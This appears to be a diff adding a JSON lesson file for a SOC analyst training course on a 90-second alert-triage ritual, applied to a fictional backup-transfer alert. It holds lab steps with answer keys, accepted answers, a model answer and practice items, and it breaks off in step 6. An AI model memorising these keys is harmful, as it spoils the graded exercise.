@@ -1,0 +1,1486 @@
+{
+ "id": "V1-C01",
+ "volume": 1,
+ "n": 1,
+ "tier": "soc101",
+ "week": 1,
+ "title": "The First Ninety Seconds",
+ "tenant": "CloudTech Solutions",
+ "mentor": "Incident Response & Crisis Manager",
+ "source": "V1-C01-The-First-Ninety-Seconds.md",
+ "read": [
+  {
+   "h": "Cold open",
+   "md": "Watch two analysts open the same alert. The first clicks it, reads the title, opens the SIEM, and starts typing a search: she's already investigating something, though she couldn't tell you exactly what. The second spends ninety seconds doing something that looks like nothing: reading every field, writing six lines in the ticket, not searching at all. Over a 200-alert week, the second analyst is faster. Over a year, the second analyst is an L2."
+  },
+  {
+   "h": "Why this matters",
+   "md": "The first ninety seconds set the trajectory of every triage. Openings done on instinct produce investigations shaped by the alert title, which, as you'll hear repeatedly in SOC 101, is the least reliable field in the event. A fixed opening ritual costs 90 seconds and buys you: no anchoring, no missed fields, a ticket that starts populated, and a mind that has formed a *question* instead of a conclusion."
+  },
+  {
+   "h": "Concepts",
+   "md": "**The ritual, six moves, fixed order:**\n\n1. **Clock in.** Note the alert's fire time and *now*. The gap tells you about queue health and evidence freshness (logs may still be ingesting; EDR cloud data may lag).\n2. **Read every field once.** Not the title, the fields: rule name, severity, entities, raw event excerpt, detection source. Fields disagree with titles more often than you'd believe.\n3. **Write the entities.** Host, user, process, IP, file, tenant: copied verbatim into the ticket (this becomes Step 1 of the full loop in T6.1).\n4. **Ask \"what would make this true, and what would make it false?\"** One sentence each. This is the hypothesis pair that prevents confirmation bias: you now have two things to look for, not one.\n5. **Check the obvious priors.** Is there an open incident on this host/user? Did this rule fire elsewhere today? Is there a maintenance window or known-noisy tag? (The handover discipline from T1.1 pays here.)\n6. **Set your budget.** Based on severity and SLA: \"this gets 10 minutes before I escalate or close.\" Say it, write it, honour it.\n\n**First impressions are data, untrusted data.** Your gut verdict after 90 seconds is right often enough to be seductive and wrong often enough to end careers. The discipline is not to suppress the impression but to *record* it and then investigate as if it didn't exist. This task makes it concrete: steps 7 to 9 score your first impressions against the full evidence.\n\n**What you are not doing yet:** searching, pivoting, decoding, escalating. The ritual is pre-investigation. Investigation begins in T6.1 with the full loop."
+  },
+  {
+   "h": "Worked example",
+   "md": "Alert: \"Anomalous logon pattern detected\", Medium, user `b.okafor`, host `CT-FIN-112`, CloudTech tenant.\n\n```\nT0: fired 04:32Z, opened 04:39Z (7 min queue lag, acceptable, logs settled)\nFIELDS: rule = UEBA logon anomaly (source: identity analytics, not a signature);\n raw excerpt shows LogonType 3 from 10.4.8.31 (internal!): title implied external\nENTITIES: user b.okafor · host CT-FIN-112 · src 10.4.8.31 · tenant cloudtech-fin\nTRUE IF: b.okafor's creds used from a machine she never uses, at an hour she never works\nFALSE IF: 10.4.8.31 is a jump box/scanner with a legitimate service touching CT-FIN-112\nPRIORS: vulnerability scan window Tuesdays 04:00 to 06:00 (handover note): today is Tuesday\nBUDGET: 10 min. Likely benign-true-positive per scan window, but VERIFY the source is the scanner.\n```\n\nNinety seconds, and the investigation has a shape: one specific thing to verify, one trap avoided (the title said \"anomalous\", the raw event said \"internal\"), and a budget. Notice the scan-window prior didn't close the ticket: it created a *verification target*."
+  },
+  {
+   "h": "Common failure modes",
+   "md": "1. Searching before writing entities: the search scope quietly inherits the title's assumption.\n2. Only asking \"what would make this true?\": one hypothesis is a conclusion wearing a lab coat.\n3. Skipping priors and re-triaging what the last shift already explained.\n4. No budget, so the interesting-looking alert eats forty minutes before you've decided anything.\n5. Trusting queue lag zero: searching a window the logs haven't finished ingesting."
+  },
+  {
+   "h": "Detection corner",
+   "md": "None yet: this chapter is method. But note move 5's dependency: known-noisy tags and maintenance windows only exist if someone maintains them. A detection team would give every rule a `falsepositives:` field. That field is where priors come from."
+  },
+  {
+   "h": "Recap",
+   "md": "- A fixed 90-second opening ritual beats talent, every shift.\n- Read fields, not titles; write entities before interpreting.\n- Two hypotheses (true-if / false-if), not one conclusion.\n- Priors create verification targets, not verdicts.\n- Set a time budget and honour it."
+  }
+ ],
+ "lab": {
+  "id": "V1-L1",
+  "title": "Lab 1.1: the ninety-second ritual on three alerts",
+  "brief": "You run the six-move ritual on ALR-2101 step by step, then give a first-impression verdict on it and two more alerts. You finish with a short reflection on where a title misled you.",
+  "dataset": "Written for the platform: a three-alert CloudTech queue snapshot with a shift handover",
+  "artifact": "Your calibration sheet: three first-impression verdicts and the reflection",
+  "rubric": [
+   [
+    "Ritual completeness",
+    64
+   ],
+   [
+    "Falsifiable hypothesis pair",
+    20
+   ],
+   [
+    "Reflection quality",
+    16
+   ]
+  ],
+  "autofail": "Any missed high-severity true positive",
+  "steps": [
+   {
+    "n": 1,
+    "kind": "fill",
+    "pts": 4,
+    "t": "Read the handover note and pull out four standing facts before you open any alert. Copy each one as the note writes it.",
+    "o": "Four standing facts from the handover are written down, each copied from the line that holds it.",
+    "help": {
+     "why": "Priors come from the handover. An analyst who skips it re-triages what the last shift already explained.",
+     "h1": "Each box asks for one value from one bullet. Find the bullet by its subject first.",
+     "h3": "Read the label of the box, find the bullet whose bold heading covers that subject, then take the one value the label asks for. Where a bullet holds two times or several figures, check which one the label names before you copy it."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Concepts",
+      "find": "move 5, checking the obvious priors"
+     },
+     {
+      "k": "data",
+      "block": 0,
+      "find": "each bullet: its subject, its hours and its figures"
+     }
+    ],
+    "data": [
+     {
+      "type": "text",
+      "title": "Shift handover",
+      "md": "**Shift handover, CloudTech Solutions (tenant `cloudtech`), Tuesday 2026-08-04. Your shift opens at 03:58Z.**\n\n- **Offsite backup.** CT-BKP-02 sends the nightly offsite backup as account `svc-backup` to backup-vendor.example (198.51.100.44), 02:30-04:30Z every night. Approved change CHG-5120, owner P. Ruiz. Expected volume 3-5 GB.\n- **Geo-IP update.** The geo-IP database used by the identity analytics was updated on 2026-08-03. Staff on the VPN come out of 203.0.113.0/28 (203.0.113.0 to 203.0.113.15). The analytics team is watching for odd locations.\n- **Leave.** j.dlamini (office desktop CT-OPS-017) is on annual leave 3-9 August. No remote access was requested.\n- **Vulnerability scan.** Tuesdays 04:00-06:00Z from 10.4.8.31.\n- **Triage budgets before you escalate or close.** High 10 minutes, Medium 15 minutes, Low 20 minutes."
+     }
+    ],
+    "fields": [
+     {
+      "label": "Time the offsite backup window closes",
+      "ans": "04:30Z",
+      "accept": [
+       "04:30",
+       "0430Z",
+       "0430",
+       "4:30",
+       "4:30Z",
+       "04:30 Z",
+       "04:30 UTC",
+       "04.30",
+       "04:30Z UTC"
+      ]
+     },
+     {
+      "label": "Address range staff on the VPN come out of",
+      "ans": "203.0.113.0/28",
+      "accept": [
+       "203.0.113.0 /28",
+       "203.0.113.0 to 203.0.113.15",
+       "203.0.113.0-203.0.113.15",
+       "203.0.113.0 - 203.0.113.15",
+       "203.0.113.0-15",
+       "203.0.113.0/28 (203.0.113.0 to 203.0.113.15)"
+      ]
+     },
+     {
+      "label": "User on annual leave",
+      "ans": "j.dlamini",
+      "accept": [
+       "jdlamini",
+       "j dlamini",
+       "j. dlamini",
+       "dlamini"
+      ]
+     },
+     {
+      "label": "Budget for a Medium alert, in minutes",
+      "ans": "15",
+      "accept": [
+       "15 minutes",
+       "15 min",
+       "15 mins",
+       "15m"
+      ]
+     }
+    ],
+    "why": "The backup bullet gives 02:30-04:30Z, so the window closes at 04:30Z; 06:00Z is when the vulnerability scan ends, which is a different line. VPN staff come out of 203.0.113.0/28; 198.51.100.44 is the backup vendor's address, not the VPN. j.dlamini is the user on leave; P. Ruiz owns the backup change. Medium is 15 minutes; 10 is the figure for High. Later steps lean on each of these, so a value taken from the wrong line becomes a wrong verdict.",
+    "how": {
+     "work": "At work, an L1 analyst does this at the start of every shift, before the first alert, so that the last shift's standing facts are in mind when an alert names the same host or user.",
+     "job": "Copy four standing facts from the handover into the four boxes.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will read the `Shift handover` the last shift left and copy four facts out of it into the four boxes.\nAt the end you know what is already explained tonight, and where each fact sits when an alert sends you back to it."
+      },
+      {
+       "k": "where",
+       "on": "readfirst",
+       "x": "`Read first`, above the answer form, lists every place this step's facts are: its evidence tabs and a section of the reading.\nOpened, it gives one line on what to look for in each place.\nEvery step has one, so look at it before you answer."
+      },
+      {
+       "k": "where",
+       "x": "In the `Shift handover` block, each bullet starts with a bold subject.\nWhat follows is the detail for that subject: who or what it concerns, when, and how much.\nRead every bullet, not only the first.",
+       "on": "data:0"
+      },
+      {
+       "k": "where",
+       "x": "Find move 5 of the ritual, `Check the obvious priors`.\nIt lists what a prior looks like: an open incident, a rule that already fired today, a maintenance window.\nThe handover is where those get written down.",
+       "on": "reading:Concepts"
+      },
+      {
+       "k": "example",
+       "x": "Take a fact no box asks for: where does the vulnerability scan come from?\nFind the bullet headed `Vulnerability scan`. It holds two things, the hours (Tuesdays 04:00-06:00Z) and a source.\nThe question says 'from', so you copy the source, 10.4.8.31, and leave the hours."
+      },
+      {
+       "k": "you",
+       "x": "Start with the first box. Read its label and find the bullet with that subject.\nCopy the value exactly as the note prints it, dots, slashes and letters included. Do the boxes in order.\nGive only what the label asks for, and type a figure as a number."
+      },
+      {
+       "k": "check",
+       "x": "Each box is checked on its own against the note, ignoring capitals and extra spaces, and each is worth a quarter of the step. Your first answer is final, so read the label twice before you copy."
+      }
+     ],
+     "try": {
+      "kind": "fill",
+      "q": "A bullet from another night's handover. Copy two values from it, as the bullet writes them.",
+      "data": {
+       "type": "text",
+       "title": "Another night's handover",
+       "md": "- **Certificate renewal.** The intranet certificate on WEB-INT-01 expires on 2026-09-12. Renewal ticket CHG-5147, owner A. Soto. Do the renewal outside office hours."
+      },
+      "fields": [
+       {
+        "label": "Date the certificate expires",
+        "key": "2026-09-12",
+        "also": [
+         "12 September 2026",
+         "12 Sep 2026",
+         "12/09/2026",
+         "2026/09/12"
+        ]
+       },
+       {
+        "label": "Owner of the renewal",
+        "key": "A. Soto",
+        "also": [
+         "A Soto",
+         "Soto",
+         "a.soto"
+        ]
+       }
+      ],
+      "yes": "The bullet gives the expiry as a date, and the label asks for that date, copied as written. The owner is the person the bullet names after the word owner, initial included.",
+      "no": "Read what each label asks for, then find that value in the bullet. Copy it as the bullet prints it."
+     }
+    }
+   },
+   {
+    "n": 2,
+    "kind": "fill",
+    "pts": 10,
+    "t": "Move 1 and 2 on ALR-2101. The shift opened at 03:58Z, so that is your \"now\". Work out the queue lag to the nearest minute and read the fields.",
+    "o": "The queue lag and two facts from the alert's fields are written down, none of them taken from the title.",
+    "help": {
+     "why": "The gap between fire time and now tells you how fresh the evidence is. Reading fields before the title stops the title steering your search.",
+     "h1": "Two clock times give you the lag. The other two answers are printed in the alert, below the title.",
+     "h3": "Take the alert's fire time and the time the shift opened, and subtract, in whole minutes. Then read the alert field by field: one names the tool that raised it and one names where the traffic went. Copy them as written."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Concepts",
+      "find": "moves 1 and 2 of the ritual"
+     },
+     {
+      "k": "data",
+      "block": 0,
+      "find": "the time, the source line and the fields under it"
+     }
+    ],
+    "data": [
+     {
+      "type": "alert",
+      "alert": {
+       "id": "ALR-2101",
+       "title": "Possible Data Exfiltration",
+       "severity": "High",
+       "time": "2026-08-04T03:41:09Z",
+       "source": "Network DLP",
+       "host": "CT-BKP-02",
+       "user": "svc-backup",
+       "tenant": "cloudtech",
+       "fields": {
+        "rule": "Outbound transfer over 2 GB to one external host in 60 minutes",
+        "process": "backupagent.exe (PID 2840)",
+        "destination": "198.51.100.44:443",
+        "bytes_out": "4.1 GB"
+       }
+      }
+     }
+    ],
+    "fields": [
+     {
+      "label": "Queue lag in minutes",
+      "ans": "17",
+      "accept": [
+       "17 minutes",
+       "17 min",
+       "17 mins",
+       "17m",
+       "17min",
+       "about 17",
+       "~17"
+      ]
+     },
+     {
+      "label": "Detection source",
+      "ans": "Network DLP",
+      "accept": [
+       "DLP",
+       "network dlp",
+       "Network data loss prevention"
+      ]
+     },
+     {
+      "label": "Destination IP",
+      "ans": "198.51.100.44",
+      "accept": [
+       "198.51.100.44:443"
+      ]
+     }
+    ],
+    "why": "The alert fired at 03:41:09Z and you opened it at 03:58Z, so the lag is 17 minutes. The source and the destination are in the fields, not in the title. Reading them first stops you searching on the title's wording.",
+    "how": {
+     "work": "At work, an L1 analyst does this in the first seconds of opening any alert: notes how long it has waited and reads its fields before the title can steer them.",
+     "job": "Work out the queue lag, then copy two facts from the alert's fields.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will do the first two moves of the ritual on `ALR-2101`.\nWork out how long the alert sat in the queue, then read its fields and copy two of them.\nAt the end you have three facts, none taken from the title."
+      },
+      {
+       "k": "where",
+       "x": "The alert card shows when the rule fired and which tool raised it.\nThe fields underneath are the raw facts the rule saw.\nThe title at the top is the one line you do not copy from.",
+       "on": "data:0"
+      },
+      {
+       "k": "where",
+       "x": "Find the `T0` line and the `FIELDS` line.\n`T0` shows the subtraction written out.\n`FIELDS` shows a source and a raw value copied from the event, with a note where they differ from the title.",
+       "on": "reading:Worked example"
+      },
+      {
+       "k": "example",
+       "x": "From the reading: b.okafor's alert fired at 04:32Z and was opened at 04:39Z. 39 minus 32 gives a queue lag of 7 minutes.\nWith seconds, round to the nearest minute: fired 02:10:40 and opened 02:15:00 is 4 minutes 20 seconds, so you write 4.\nIts source read 'identity analytics', copied as printed."
+      },
+      {
+       "k": "you",
+       "x": "First box: take the alert's fire time and the time your shift opened, subtract, and type the minutes as a number.\nSecond box: copy the tool that raised the alert, as printed.\nThird box: find the field that says where the traffic went and type the address. The port after the colon is optional."
+      }
+     ],
+     "try": {
+      "kind": "fill",
+      "q": "A different alert. You open it at 03:02Z. Work out the queue lag to the nearest minute and copy the detection source.",
+      "data": {
+       "type": "alert",
+       "alert": {
+        "id": "ALR-2090",
+        "title": "Bulk Mail To Outside Recipients",
+        "severity": "Medium",
+        "time": "2026-08-04T02:51:20Z",
+        "source": "Email gateway",
+        "host": "CT-MAIL-01",
+        "user": "svc-report",
+        "fields": {
+         "rule": "More than 500 messages to external recipients in 10 minutes",
+         "messages_sent": "640"
+        }
+       }
+      },
+      "fields": [
+       {
+        "label": "Queue lag in minutes",
+        "key": "11",
+        "also": [
+         "11 minutes",
+         "11 min",
+         "11 mins",
+         "11m",
+         "about 11",
+         "eleven"
+        ]
+       },
+       {
+        "label": "Detection source",
+        "key": "Email gateway",
+        "also": [
+         "email gateway",
+         "mail gateway"
+        ]
+       }
+      ],
+      "yes": "From 02:51:20 to 03:02:00 is 10 minutes 40 seconds, which rounds to 11. The source line reads Email gateway, copied as printed and not taken from the title.",
+      "no": "Subtract the fire time from the time you opened the alert and round to the nearest minute. Copy the source from the Source line, not from the title."
+     }
+    }
+   },
+   {
+    "n": 3,
+    "kind": "multi",
+    "pts": 10,
+    "t": "Move 3 on ALR-2101. Tick everything that belongs in the entity list. The entity list records facts, not your reading of them.",
+    "o": "The entity list holds only things the alert states, copied as written.",
+    "help": {
+     "why": "Entities written before interpretation keep the search scope honest. A list with a conclusion in it has already decided the case.",
+     "h1": "Ask of each option: is this printed in the alert, or is it somebody's reading of the alert?",
+     "h3": "Go through the alert's host, user, process, address and tenant values and tick the options that match one of them exactly. Anything that says what the activity means, good or bad, stays unticked."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Concepts",
+      "find": "move 3: which kinds of thing count as entities"
+     },
+     {
+      "k": "data",
+      "block": 0,
+      "find": "every value in the alert, top to bottom"
+     }
+    ],
+    "data": [
+     {
+      "type": "alert",
+      "alert": {
+       "id": "ALR-2101",
+       "title": "Possible Data Exfiltration",
+       "severity": "High",
+       "time": "2026-08-04T03:41:09Z",
+       "source": "Network DLP",
+       "host": "CT-BKP-02",
+       "user": "svc-backup",
+       "tenant": "cloudtech",
+       "fields": {
+        "rule": "Outbound transfer over 2 GB to one external host in 60 minutes",
+        "process": "backupagent.exe (PID 2840)",
+        "destination": "198.51.100.44:443",
+        "bytes_out": "4.1 GB"
+       }
+      }
+     }
+    ],
+    "opt": [
+     "CT-BKP-02",
+     "svc-backup",
+     "198.51.100.44",
+     "backupagent.exe",
+     "cloudtech",
+     "backup-vendor.example",
+     "Data exfiltration",
+     "Authorised transfer"
+    ],
+    "ans": [
+     0,
+     1,
+     2,
+     3,
+     4
+    ],
+    "why": "Host, user, destination, process and tenant are all named in the alert, so they go in verbatim. \"Data exfiltration\" and \"Authorised transfer\" are interpretations: writing either one means you have already decided what the alert is. backup-vendor.example is a real name, but it comes from the handover, not from this alert. Until you have checked that the address belongs to it, writing it in assumes the prior is right.",
+    "how": {
+     "work": "At work, an L1 analyst does this before running any search: the host, account, process and addresses go into the ticket exactly as the alert prints them, so the search starts from facts.",
+     "job": "Tick every option that belongs in the entity list for the alert.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will build the entity list for `ALR-2101` by ticking options.\nAt the end you have a list you could paste into the ticket and search from."
+      },
+      {
+       "k": "where",
+       "x": "Read every line of the alert card: host, user, tenant, then the fields below.\nAn entity is a thing you could search for: a machine, an account, a program, an address, a file, a customer.",
+       "on": "data:0"
+      },
+      {
+       "k": "where",
+       "x": "Find move 3, `Write the entities`.\nIt names the six kinds of entity and says they go into the ticket verbatim, which means copied, not summarised.",
+       "on": "reading:Concepts"
+      },
+      {
+       "k": "example",
+       "x": "From the reading: b.okafor's alert held user b.okafor, host CT-FIN-112 and src 10.4.8.31, and the entity line copies those as printed.\nThe alert also printed a rule name, 'UEBA logon anomaly', and a severity, Medium.\nNeither goes on the line: they describe the alert, and you cannot search a machine or an account for them."
+      },
+      {
+       "k": "you",
+       "x": "Go down the options one at a time and look for each on the alert card.\nAsk two things: could you search for it, and does this alert print it?\nTick it only if both answers are yes."
+      },
+      {
+       "k": "check",
+       "x": "Every right tick earns a share of the points and every wrong tick cancels a right one. The step counts as right only when your ticks match the list exactly."
+      }
+     ],
+     "try": {
+      "kind": "multi",
+      "q": "A different alert. Tick everything that belongs in its entity list.",
+      "data": {
+       "type": "alert",
+       "alert": {
+        "id": "ALR-2088",
+        "title": "Suspicious PowerShell Download",
+        "severity": "High",
+        "time": "2026-08-04T01:12:44Z",
+        "source": "EDR",
+        "host": "CT-HR-027",
+        "user": "r.adeyemi",
+        "fields": {
+         "process": "powershell.exe (PID 3312)",
+         "remote_address": "192.0.2.80:80"
+        }
+       }
+      },
+      "opt": [
+       "CT-HR-027",
+       "Suspicious PowerShell Download",
+       "192.0.2.80",
+       "EDR",
+       "powershell.exe"
+      ],
+      "key": [
+       0,
+       2,
+       4
+      ],
+      "yes": "Host, address and process are printed in the alert, and each can be searched for. The tool that raised it is not a thing in the environment, and the title is only a label.",
+      "no": "Ask of each option: could I search for it, and does this alert print it? Tick only those where both answers are yes."
+     }
+    }
+   },
+   {
+    "n": 4,
+    "kind": "write",
+    "pts": 20,
+    "min_words": 30,
+    "t": "Move 4 on ALR-2101. Write the hypothesis pair: one sentence that begins \"True if\" and one that begins \"False if\". Each must name something specific you could look for. Use the alert's own values: the address the data went to, and the host, account or process that sent it.",
+    "o": "Two sentences exist, one for each outcome, and each names something you could go and check.",
+    "help": {
+     "why": "One hypothesis is a conclusion in disguise. Two give you something to look for on each side, which is what prevents confirmation bias.",
+     "h1": "Each sentence should point at a fact you could find in a log, not at a feeling.",
+     "h3": "Start from the entities you listed. For the hostile reading, say which of them would have to be wrong or unexpected. For the innocent reading, say which of them would have to match something approved. Name specific values from the alert in both sentences."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Concepts",
+      "find": "move 4 and its two one-sentence questions"
+     },
+     {
+      "k": "read",
+      "sec": "Worked example",
+      "find": "the two lines after ENTITIES, as a pattern for wording"
+     },
+     {
+      "k": "data",
+      "block": 0,
+      "find": "where the data went, and which host, account and process sent it"
+     }
+    ],
+    "data": [
+     {
+      "type": "alert",
+      "alert": {
+       "id": "ALR-2101",
+       "title": "Possible Data Exfiltration",
+       "severity": "High",
+       "time": "2026-08-04T03:41:09Z",
+       "source": "Network DLP",
+       "host": "CT-BKP-02",
+       "user": "svc-backup",
+       "tenant": "cloudtech",
+       "fields": {
+        "rule": "Outbound transfer over 2 GB to one external host in 60 minutes",
+        "process": "backupagent.exe (PID 2840)",
+        "destination": "198.51.100.44:443",
+        "bytes_out": "4.1 GB"
+       }
+      }
+     }
+    ],
+    "must": [
+     [
+      "true if"
+     ],
+     [
+      "false if"
+     ],
+     [
+      "198.51.100.44",
+      "destination",
+      "address",
+      "ip",
+      "vendor"
+     ],
+     [
+      "ct-bkp-02",
+      "svc-backup",
+      "backup"
+     ]
+    ],
+    "model": "TRUE IF: the 4.1 GB went somewhere CloudTech has not approved, or svc-backup was used from a machine other than CT-BKP-02. FALSE IF: the destination 198.51.100.44 is the offsite backup vendor, the transfer is run by backupagent.exe on CT-BKP-02 under svc-backup, and it sits inside the approved nightly window and volume.",
+    "how": {
+     "work": "At work, an L1 analyst does this before the first search, so that they go looking for evidence on both sides and not only for proof of what the title says.",
+     "job": "Write one sentence for the alert being a real attack and one for it being innocent.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will write two sentences about `ALR-2101`.\nOne says what you would find if the alert is a real attack. The other says what you would find if it is innocent.\nAt the end you have two things to go and check, not one."
+      },
+      {
+       "k": "where",
+       "x": "Reread the alert card. Every value on it is something you could look for in a log.\nBuild both sentences from those values, not from the title.",
+       "on": "data:0"
+      },
+      {
+       "k": "where",
+       "x": "Find the two lines that come after `ENTITIES`.\nEach one names a fact from that alert and says what would have to be so for that reading.\nCopy the shape, not the content.",
+       "on": "reading:Worked example"
+      },
+      {
+       "k": "example",
+       "x": "An invented alert: 'Many failed logons on VPN-GW-01'.\nA weak pair: 'One side says it is an attack. The other says it is nothing.' Nothing to look for.\nA strong pair: 'One side says the failures come from one source outside the company's ranges and name accounts that do not exist. The other says they come from the office ranges and every account exists.'"
+      },
+      {
+       "k": "you",
+       "x": "Open one sentence with each of the two phrases the step gives you.\nFinish the first with a fact you could look for that would make this a real attack, and the second with a fact that would make it innocent.\nUse real values from the alert card in both, written as the card writes them. Aim for 30 words or more."
+      },
+      {
+       "k": "check",
+       "x": "The check reads key words, not style, and counts your words: at least 30. It cannot judge your reasoning, so compare yours with the model answer shown afterwards."
+      }
+     ],
+     "try": {
+      "kind": "pick",
+      "q": "An invented alert: 'New Inbox Forwarding Rule', user m.osei. Which hypothesis pair gives you something to look for on each side?",
+      "opt": [
+       "True if the rule was made on a weekend, when nobody else is around to see it. False if the rule has an ordinary name such as Invoices, which an attacker would never choose.",
+       "True if the rule sends mail to an outside mailbox m.osei has never written to. False if it sends to her own second mailbox and she created it during working hours.",
+       "True if the rule moves mail into a folder that m.osei does not open. False if it also keeps a copy in her inbox, since a copy left behind means nothing is hidden."
+      ],
+      "key": 1,
+      "yes": "Each sentence names something you could look up: where the mail goes and when the rule was made. The other pairs name a weekend or a folder, but neither tells you where the mail goes.",
+      "no": "Ask of each sentence: what exactly would I go and look for? Some pairs name nothing you could check."
+     }
+    }
+   },
+   {
+    "n": 5,
+    "kind": "pick",
+    "pts": 8,
+    "t": "Move 5 on ALR-2101. Which line of the handover is the prior that bears on this alert?",
+    "o": "One handover line is chosen as the prior for this alert, because its details match the alert's entities.",
+    "help": {
+     "why": "A prior does not close a ticket. It tells you the one thing to verify, and saves you from re-deriving what the last shift knew.",
+     "h1": "Match on entities, not on topic.",
+     "h3": "Take the alert's host, account, address and fire time. Check each handover line for the same values. The line where several of them line up is your prior. Then recall what the chapter says a prior gives you."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Worked example",
+      "find": "how the scan-window prior was used"
+     },
+     {
+      "k": "data",
+      "block": 0,
+      "find": "the host, account, address and hours in each bullet"
+     },
+     {
+      "k": "data",
+      "block": 1,
+      "find": "the same four values in the alert"
+     }
+    ],
+    "data": [
+     {
+      "type": "text",
+      "title": "Shift handover",
+      "md": "**Shift handover, CloudTech Solutions (tenant `cloudtech`), Tuesday 2026-08-04. Your shift opens at 03:58Z.**\n\n- **Offsite backup.** CT-BKP-02 sends the nightly offsite backup as account `svc-backup` to backup-vendor.example (198.51.100.44), 02:30-04:30Z every night. Approved change CHG-5120, owner P. Ruiz. Expected volume 3-5 GB.\n- **Geo-IP update.** The geo-IP database used by the identity analytics was updated on 2026-08-03. Staff on the VPN come out of 203.0.113.0/28 (203.0.113.0 to 203.0.113.15). The analytics team is watching for odd locations.\n- **Leave.** j.dlamini (office desktop CT-OPS-017) is on annual leave 3-9 August. No remote access was requested.\n- **Vulnerability scan.** Tuesdays 04:00-06:00Z from 10.4.8.31.\n- **Triage budgets before you escalate or close.** High 10 minutes, Medium 15 minutes, Low 20 minutes."
+     },
+     {
+      "type": "alert",
+      "alert": {
+       "id": "ALR-2101",
+       "title": "Possible Data Exfiltration",
+       "severity": "High",
+       "time": "2026-08-04T03:41:09Z",
+       "source": "Network DLP",
+       "host": "CT-BKP-02",
+       "user": "svc-backup",
+       "tenant": "cloudtech",
+       "fields": {
+        "rule": "Outbound transfer over 2 GB to one external host in 60 minutes",
+        "process": "backupagent.exe (PID 2840)",
+        "destination": "198.51.100.44:443",
+        "bytes_out": "4.1 GB"
+       }
+      }
+     }
+    ],
+    "opt": [
+     "The offsite backup entry",
+     "The geo-IP update",
+     "The leave entry for j.dlamini",
+     "The vulnerability scan window",
+     "None of them apply, so start searching"
+    ],
+    "ans": 0,
+    "why": "The host, account, destination and time of day all line up with the backup entry. The prior does not close the ticket. It gives you one thing to verify: that the transfer really is the backup job, to the vendor, inside the window.",
+    "how": {
+     "work": "At work, an L1 analyst does this before investigating: checks whether the last shift, a change record or a maintenance window already explains the alert, and notes what still has to be verified.",
+     "job": "Choose the one handover line that bears on the alert.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will match `ALR-2101` against the handover and choose the one line that bears on it.\nAt the end you have a prior: a standing fact that might explain the alert, and one thing you must still verify."
+      },
+      {
+       "k": "where",
+       "x": "This is the `Shift handover`, opened from the toolbar as `Handover notes`, so it sits in its own window.\nFor each bullet, pick out its host, account, address and hours.\nSome bullets have only one or two of these.",
+       "on": "tool:queue"
+      },
+      {
+       "k": "where",
+       "x": "On the alert card, pick out the same four things: host, user, the address in the fields, and the time it fired.\nYou are looking for the bullet where several of them agree, not just one.",
+       "on": "data:1"
+      },
+      {
+       "k": "example",
+       "x": "From the reading: b.okafor's logon alert came from 10.4.8.31 at 04:32Z on a Tuesday.\nThe handover line 'Vulnerability scan, Tuesdays 04:00-06:00Z from 10.4.8.31' matches on address, day and hour: three values, so it is the prior.\nA line that only shared the word 'logon' would match on topic and prove nothing."
+      },
+      {
+       "k": "you",
+       "x": "Write the alert's four values on one line.\nGo down the handover bullets and count how many of the four each one matches.\nChoose the option for the bullet with the most matches.\nA bullet that shares only a topic with the alert is not a match."
+      }
+     ],
+     "try": {
+      "kind": "pick",
+      "q": "Which handover line is the prior for this alert?",
+      "data": {
+       "type": "text",
+       "title": "A practice handover and alert",
+       "md": "**Handover**\n\n- **Patch push.** PATCH-01 pushes updates 01:00-02:00Z as `svc-patch`.\n- **Printer fleet.** Firmware update on PRN-* printers, Wednesday 03:00Z.\n\n**Alert:** mass file writes, host PATCH-01, account `svc-patch`, 01:20Z."
+      },
+      "opt": [
+       "Neither, so start searching",
+       "The printer fleet line",
+       "The patch push line"
+      ],
+      "key": 2,
+      "yes": "Host, account and hour all agree with the patch push line: three values. A prior is the line where several values agree, and it still leaves one thing to verify.",
+      "no": "Count how many of the alert's values (host, account, time) each line matches. Pick the line with the most matches."
+     }
+    }
+   },
+   {
+    "n": 6,
+    "kind": "pick",
+    "pts": 6,
+    "t": "Move 6 on ALR-2101. How long do you give it before you escalate or close?",
+    "o": "A time budget for this alert is chosen from the handover and could be written in the ticket.",
+    "help": {
+     "why": "Without a budget, an interesting alert eats forty minutes before you have decided anything.",
+     "h1": "The budget is not your choice tonight. Somebody has already set it.",
+     "h3": "Read the alert's severity. Find the handover line that sets budgets by severity. Take the figure for this alert's level."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Concepts",
+      "find": "move 6"
+     },
+     {
+      "k": "data",
+      "block": 0,
+      "find": "the last bullet"
+     },
+     {
+      "k": "data",
+      "block": 1,
+      "find": "the severity"
+     }
+    ],
+    "data": [
+     {
+      "type": "text",
+      "title": "Shift handover",
+      "md": "**Shift handover, CloudTech Solutions (tenant `cloudtech`), Tuesday 2026-08-04. Your shift opens at 03:58Z.**\n\n- **Offsite backup.** CT-BKP-02 sends the nightly offsite backup as account `svc-backup` to backup-vendor.example (198.51.100.44), 02:30-04:30Z every night. Approved change CHG-5120, owner P. Ruiz. Expected volume 3-5 GB.\n- **Geo-IP update.** The geo-IP database used by the identity analytics was updated on 2026-08-03. Staff on the VPN come out of 203.0.113.0/28 (203.0.113.0 to 203.0.113.15). The analytics team is watching for odd locations.\n- **Leave.** j.dlamini (office desktop CT-OPS-017) is on annual leave 3-9 August. No remote access was requested.\n- **Vulnerability scan.** Tuesdays 04:00-06:00Z from 10.4.8.31.\n- **Triage budgets before you escalate or close.** High 10 minutes, Medium 15 minutes, Low 20 minutes."
+     },
+     {
+      "type": "alert",
+      "alert": {
+       "id": "ALR-2101",
+       "title": "Possible Data Exfiltration",
+       "severity": "High",
+       "time": "2026-08-04T03:41:09Z",
+       "source": "Network DLP",
+       "host": "CT-BKP-02",
+       "user": "svc-backup",
+       "tenant": "cloudtech",
+       "fields": {
+        "rule": "Outbound transfer over 2 GB to one external host in 60 minutes",
+        "process": "backupagent.exe (PID 2840)",
+        "destination": "198.51.100.44:443",
+        "bytes_out": "4.1 GB"
+       }
+      }
+     }
+    ],
+    "opt": [
+     "15 minutes",
+     "10 minutes",
